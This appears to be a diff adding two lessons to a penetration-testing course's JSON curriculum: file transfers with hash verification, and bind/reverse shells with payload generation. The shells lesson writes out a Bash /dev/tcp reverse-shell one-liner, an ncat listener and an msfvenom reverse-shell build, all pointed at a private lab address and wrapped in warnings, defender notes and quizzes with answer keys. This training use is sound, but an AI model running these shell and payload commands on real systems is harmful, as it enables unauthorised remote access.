@@ -20,6 +20,8 @@
         "bash-automation",
         "pentest-methodology",
         "assessment-setup",
+        "file-transfers",
+        "shells-payloads",
         "nmap-enumeration",
         "service-enumeration",
         "web-proxy",
@@ -43,7 +45,7 @@
         "pentest-reporting",
         "wifi-corporate-networks"
       ],
-      "assessments": 32,
+      "assessments": 34,
       "reward": "Penetration Testing portfolio",
       "prerequisites": []
     },
@@ -4762,6 +4764,286 @@
         "explanation": "A complete assessment connects the wireless control plane to actual internal exposure and verified remediation."
       },
       "deliverable": "Corporate wireless assessment report with engagement scope, AP inventory, EAP/RADIUS evidence, guest segmentation, internal AD path analysis and retest results."
+    },
+    {
+      "id": "file-transfers",
+      "path": "pentest",
+      "title": "File Transfers and Evidence Integrity",
+      "level": "Intermediate",
+      "duration": "4–6 h",
+      "summary": "Move controlled files between Kali and disposable Linux/Windows targets with SSH, SFTP and temporary HTTP services; verify hashes and permissions.",
+      "prerequisites": [
+        "assessment-setup",
+        "linux-fundamentals"
+      ],
+      "tools": [
+        "scp",
+        "sftp",
+        "curl",
+        "Python",
+        "sha256sum",
+        "PowerShell"
+      ],
+      "sections": [
+        {
+          "id": "ssh-transfer",
+          "title": "SSH, SCP and SFTP transfers",
+          "theory": "File movement is a routine part of an assessment: collecting an approved file, transferring a harmless test payload into a target VM or moving evidence into the analyst workspace. Choose the protocol based on target support, authentication and network constraints.",
+          "deepDive": "SCP copies files through SSH. SFTP provides an interactive file-transfer subsystem over SSH. SSH host-key verification protects against silently trusting a different server; do not disable it to make a transfer work. A file's name or extension does not establish its content or integrity.",
+          "workflow": "Create a synthetic file, hash it, transfer it to the assigned target VM using its private address, then hash the received copy and compare results.",
+          "commands": [
+            {
+              "command": "printf 'CyberQuest lab transfer\\n' > evidence.txt && sha256sum evidence.txt",
+              "environment": "Kali host · normal user · practice directory",
+              "purpose": "Create a harmless sample and record its SHA-256 digest before transfer.",
+              "options": [
+                "printf writes the sample text and newline",
+                " > redirects output to evidence.txt and overwrites that file if it exists",
+                "&& runs the hash only if file creation succeeds",
+                "sha256sum calculates the digest"
+              ],
+              "expected": "A SHA-256 digest line ending in evidence.txt.",
+              "boundary": "Use a new practice directory and synthetic content; do not overwrite real evidence."
+            },
+            {
+              "command": "scp -P <SSH_PORT> ./evidence.txt <LAB_USER>@<TARGET_VM_IP>:/tmp/evidence.txt",
+              "environment": "Kali host → named private Linux target VM",
+              "purpose": "Copy the sample over the target's SSH service.",
+              "options": [
+                "scp is the secure-copy client",
+                "-P selects the SSH port (uppercase P)",
+                "./evidence.txt is the local source",
+                "LAB_USER is the synthetic lab account",
+                "TARGET_VM_IP is the exact private VM IP",
+                "/tmp/evidence.txt is the remote destination"
+              ],
+              "expected": "After host-key verification and successful authentication, SCP reports the transfer size/progress and returns to the shell.",
+              "boundary": "Only use the assigned private VM. Confirm the host key after rebuilding a guest; do not disable host-key checking blindly."
+            }
+          ],
+          "practice": "Compare source and destination hashes. Record account, destination path, file mode, timestamp, authentication method and transfer outcome.",
+          "defender": "Monitor unusual SSH/SFTP sessions, file creation, unexpected transfer volume and remote commands. Restrict SSH forwarding and file-transfer permissions where not needed.",
+          "quiz": {
+            "question": "What provides the strongest check that a file transferred intact?",
+            "choices": [
+              "Matching filenames",
+              "Comparing source and destination cryptographic hashes",
+              "Checking that SCP displayed 100%",
+              "Matching file extensions"
+            ],
+            "correct": 1,
+            "explanation": "Matching hashes support byte-for-byte integrity; filenames and progress do not."
+          },
+          "workedExample": "A source SHA-256 and destination SHA-256 that match show the two files contain identical bytes; keep the values in the transfer record.",
+          "troubleshooting": "Permission denied: check account/path permissions. Host-key changed: verify the VM was rebuilt before updating known_hosts. Connection refused: check SSH service and private address.",
+          "cleanup": "Delete only the temporary /tmp copy on the disposable target and retain the source as long as the exercise requires."
+        },
+        {
+          "id": "http-transfer",
+          "title": "Temporary HTTP transfer and evidence verification",
+          "theory": "A temporary HTTP server is useful for moving a benign file between isolated hosts when SSH is not available. HTTP is not encrypted or authenticated, so bind it to a private lab address, limit the listening window and verify hashes after transfer.",
+          "deepDive": "Python's http.server can provide a simple read-only download directory. It is not a production file server. Avoid serving your home directory or a directory containing private files; use a dedicated folder containing only the lab fixture.",
+          "workflow": "Start a short-lived Python HTTP server on a host-only interface, download the file from the test VM, compare hashes and stop the server.",
+          "commands": [
+            {
+              "command": "python3 -m http.server 8000 --bind 10.77.0.1 --directory ./transfer",
+              "environment": "Kali host · normal user · host-only lab interface",
+              "purpose": "Serve only the dedicated transfer folder on the private lab address.",
+              "options": [
+                "python3 starts the interpreter",
+                "-m http.server runs Python's built-in HTTP server",
+                "8000 selects the TCP port",
+                "--bind limits the listening address to 10.77.0.1",
+                "--directory selects the only directory served"
+              ],
+              "expected": "The server reports that it is serving the selected directory on port 8000.",
+              "boundary": "Use only when 10.77.0.1 is the host-only lab interface. Do not bind to 0.0.0.0 or serve your home directory."
+            },
+            {
+              "command": "curl -fSLO http://10.77.0.1:8000/evidence.txt && sha256sum evidence.txt",
+              "environment": "Disposable Linux target VM · normal user",
+              "purpose": "Download the approved sample file and hash the local copy.",
+              "options": [
+                "-f fails on HTTP error status",
+                "-S shows errors",
+                "-L follows redirects",
+                "-O saves using the remote filename",
+                "&& runs sha256sum only after successful download"
+              ],
+              "expected": "curl reports a download and sha256sum prints the local file digest.",
+              "boundary": "The URL must point to your host-only lab interface. Stop the HTTP server after the transfer."
+            }
+          ],
+          "practice": "Repeat with SFTP, then document when HTTP is unsuitable because confidentiality or authentication is required.",
+          "defender": "Use HTTPS/SFTP for sensitive transfers, restrict exposed listeners, monitor web-server logs and verify file hashes.",
+          "quiz": {
+            "question": "Why should a temporary HTTP server bind to the host-only IP?",
+            "choices": [
+              "To let every device on the internet download files",
+              "To limit exposure to the isolated lab network",
+              "To disable TCP",
+              "To encrypt HTTP"
+            ],
+            "correct": 1,
+            "explanation": "Binding to the lab interface reduces the number of systems that can reach the temporary service."
+          },
+          "workedExample": "If the temporary server is bound to 10.77.0.1, only systems routed to that host-only interface can access it; compare hashes after download.",
+          "troubleshooting": "Address not available: confirm the lab interface/IP. Port busy: identify the existing listener with ss -lntp. Download 404: verify the server's working directory and filename.",
+          "cleanup": "Stop the server with Ctrl+C and verify port 8000 is no longer listening."
+        }
+      ],
+      "assessment": {
+        "question": "Why verify a transfer with hashes?",
+        "choices": [
+          "To encrypt the file",
+          "To confirm the received bytes match the source",
+          "To give the file a new name",
+          "To grant remote access"
+        ],
+        "correct": 1,
+        "explanation": "Hashes allow integrity comparison independent of the filename or transfer progress."
+      },
+      "deliverable": "Transfer record with source/destination, protocol, account, hash comparison, permissions, timestamp and cleanup status."
+    },
+    {
+      "id": "shells-payloads",
+      "path": "pentest",
+      "title": "Shells, Payloads and Foothold Validation",
+      "level": "Intermediate",
+      "duration": "6–8 h",
+      "summary": "Understand bind/reverse shells, listener direction, PTYs, payload formats, staged/stageless behaviour and controlled foothold validation on disposable targets.",
+      "prerequisites": [
+        "assessment-setup",
+        "linux-fundamentals",
+        "networking-foundations"
+      ],
+      "tools": [
+        "Netcat",
+        "Ncat",
+        "Socat",
+        "Metasploit",
+        "msfvenom",
+        "Bash",
+        "Python"
+      ],
+      "sections": [
+        {
+          "id": "shell-directions",
+          "title": "Bind shells, reverse shells and terminal interaction",
+          "theory": "A shell is a command interpreter. A bind shell listens on the target and waits for the tester to connect. A reverse shell makes the target initiate a connection back to the tester. Network egress/ingress policy, routing and listener bind addresses determine which direction can work.",
+          "deepDive": "A connection callback is not proof of administrator privileges. Validate identity, groups, process ancestry, filesystem access and the host's security boundary. A raw TCP shell may lack a proper pseudo-terminal (PTY); that affects job control, signals, line editing and interactive commands.",
+          "workflow": "Use only the host-only AD lab network. Start a listener bound to the host-only Kali address, connect from a disposable target VM and run identity checks. Close the listener and confirm the port is gone.",
+          "commands": [
+            {
+              "command": "ncat --listen --verbose --port 4444 --bind 10.77.0.1",
+              "environment": "Kali host · normal user · host-only interface",
+              "purpose": "Open a TCP listener bound only to the private lab address.",
+              "options": [
+                "ncat is Nmap's Netcat-compatible utility",
+                "--listen waits for an incoming connection",
+                "--verbose prints connection details",
+                "--port selects TCP 4444",
+                "--bind restricts listening to 10.77.0.1"
+              ],
+              "expected": "Ncat waits for a local-lab connection; ss -lnt shows 10.77.0.1:4444 listening.",
+              "boundary": "Only bind to the host-only lab address; do not expose a listener on a public or household interface."
+            },
+            {
+              "command": "bash -c 'bash -i >& /dev/tcp/10.77.0.1/4444 0>&1'",
+              "environment": "Disposable Linux target VM · synthetic low-privilege account",
+              "purpose": "Connect the test VM back to the Kali listener to demonstrate reverse-shell direction.",
+              "options": [
+                "bash -c runs the supplied command string",
+                "bash -i starts an interactive Bash shell",
+                "/dev/tcp/host/port opens a TCP connection from Bash",
+                "10.77.0.1:4444 is the lab listener",
+                "file descriptor redirections connect shell input/output to the socket"
+              ],
+              "expected": "The listener receives a connection and displays an interactive shell session; behaviour depends on Bash and terminal support.",
+              "boundary": "Only run in the disposable VM with a host-only route to 10.77.0.1. Never paste this into a normal workstation or remote system."
+            }
+          ],
+          "practice": "Draw bind and reverse traffic flows, identify which side listens, prove the user identity after connection and explain why a callback does not prove privilege escalation.",
+          "defender": "Look for shells spawned by unexpected services, unusual outbound connections, suspicious process ancestry and unexpected listeners. Restrict egress and alert on command interpreters launched by web/database services.",
+          "quiz": {
+            "question": "In a reverse shell, which system initiates the TCP connection?",
+            "choices": [
+              "The tester's listener",
+              "The target initiates the callback to the tester",
+              "The DNS server",
+              "The router initiates it"
+            ],
+            "correct": 1,
+            "explanation": "The target starts the outbound connection to a listener running on the tester."
+          },
+          "workedExample": "The reverse connection to 10.77.0.1:4444 establishes a shell channel. Run whoami/id inside the session to identify the actual account and privileges.",
+          "troubleshooting": "Connection refused: listener is not active. Timeout: verify host-only route and VM firewall. Shell has no prompt: send a newline and verify the remote process; do not assume a TTY.",
+          "cleanup": "Exit the session, stop Ncat with Ctrl+C and verify 4444 is no longer listening."
+        },
+        {
+          "id": "payload-types",
+          "title": "Payload generation, transfer and safe validation",
+          "theory": "A payload is code or a command that performs an action on the target. A staged payload downloads or receives later stages; a stageless payload includes more functionality at once. Architecture, operating system, transport, listener configuration and endpoint controls must match.",
+          "deepDive": "msfvenom generates payload artifacts and can encode/format them for a platform. The generated file is an executable program. A successful session proves code execution and a communication path only; it does not establish persistence, lateral movement or administrator rights.",
+          "workflow": "Generate a harmlessly scoped reverse-shell payload for a disposable Linux guest on the private lab subnet, hash it, transfer it and execute it only after snapshotting the target.",
+          "commands": [
+            {
+              "command": "msfvenom -p linux/x64/shell_reverse_tcp LHOST=10.77.0.1 LPORT=4444 -f elf -o ./cq-lab.elf",
+              "environment": "Kali host · normal user · assessment workspace",
+              "purpose": "Build a Linux x64 reverse-shell executable that calls back to the host-only listener.",
+              "options": [
+                "-p selects a Linux x64 reverse TCP payload",
+                "LHOST sets the callback to the host-only Kali IP",
+                "LPORT sets TCP 4444",
+                "-f elf selects Linux ELF output",
+                "-o writes the artifact to the named path"
+              ],
+              "expected": "msfvenom prints payload size/format information and creates cq-lab.elf.",
+              "boundary": "Only generate for the disposable CyberQuest target VM and the private 10.77.0.0/24 network. Never deploy on your host or a production system."
+            },
+            {
+              "command": "sha256sum ./cq-lab.elf && file ./cq-lab.elf",
+              "environment": "Kali host · normal user",
+              "purpose": "Record the generated artifact hash and confirm its file type before transfer.",
+              "options": [
+                "sha256sum calculates SHA-256",
+                "&& runs file only after hashing succeeds",
+                "file identifies the executable format and architecture"
+              ],
+              "expected": "A SHA-256 digest and a Linux ELF executable classification.",
+              "boundary": "Keep the payload inside the lab workspace and remove it after the exercise."
+            }
+          ],
+          "practice": "Record payload type, architecture, callback address/port, hash, transfer method, target account, process tree and evidence of execution.",
+          "defender": "Monitor process creation, executable files in writable directories, unexpected outbound callbacks, endpoint prevention events and child processes of services.",
+          "quiz": {
+            "question": "A successful reverse-shell session proves what by itself?",
+            "choices": [
+              "The host is fully compromised as administrator",
+              "The payload executed and a connection was established",
+              "Persistence is installed",
+              "The network is safe"
+            ],
+            "correct": 1,
+            "explanation": "Privilege, impact and persistence must be validated separately."
+          },
+          "workedExample": "A callback to 10.77.0.1:4444 followed by whoami showing the synthetic low-privilege user proves code execution as that account, not administrator access.",
+          "troubleshooting": "No callback: check the listener, private route, target firewall and architecture. Payload blocked: preserve the endpoint alert rather than disabling security controls.",
+          "cleanup": "Stop the session, remove cq-lab.elf from both disposable machines, revert the target snapshot and verify no payload process remains."
+        }
+      ],
+      "assessment": {
+        "question": "Which statement best describes staged vs stageless payloads?",
+        "choices": [
+          "They are different network cards",
+          "Staged payloads receive later components; stageless payloads carry more functionality at once",
+          "A reverse shell is always staged",
+          "A payload proves administrator access"
+        ],
+        "correct": 1,
+        "explanation": "The distinction describes how payload components are delivered and executed."
+      },
+      "deliverable": "Foothold-validation record with listener, payload hash, network direction, identity, privilege and cleanup proof."
     }
   ],
   "pairings": [
